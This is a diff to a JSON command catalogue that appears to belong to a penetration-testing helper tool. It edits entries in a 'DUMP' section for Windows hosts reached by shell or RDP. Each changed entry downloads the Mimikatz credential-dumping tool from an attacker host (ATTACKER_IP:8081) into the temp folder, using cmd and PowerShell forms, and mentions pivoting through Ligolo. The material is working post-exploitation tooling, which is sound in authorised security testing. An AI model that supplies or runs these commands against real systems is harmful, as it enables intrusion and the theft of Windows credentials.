@@ -21840,7 +21840,7 @@
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
-    "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
+    "explanation": "Download Mimikatz with Invoke-WebRequest. At a PowerShell prompt use the direct iwr form; at a cmd prompt the command starts PowerShell for you. The Pivot IP is used when Ligolo is on.",
     "section": "DUMP",
     "route": "A shell on the box",
     "fallback": true,
@@ -21848,7 +21848,10 @@
      "winrm",
      "revshell",
      "shell"
-    ]
+    ],
+    "shellCmd": {
+     "ps": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile \"$env:TEMP\\mk.exe\""
+    }
    },
    {
     "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
@@ -21954,10 +21957,13 @@
    },
    {
     "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
-    "explanation": "The PowerShell form",
+    "explanation": "Download Mimikatz with Invoke-WebRequest. At a PowerShell prompt use the direct iwr form; at a cmd prompt the command starts PowerShell for you. The Pivot IP is used when Ligolo is on.",
     "section": "DUMP",
     "route": "RDP session on the box",
-    "fallback": true
+    "fallback": true,
+    "shellCmd": {
+     "ps": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile \"$env:TEMP\\mk.exe\""
+    }
    },
    {
     "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
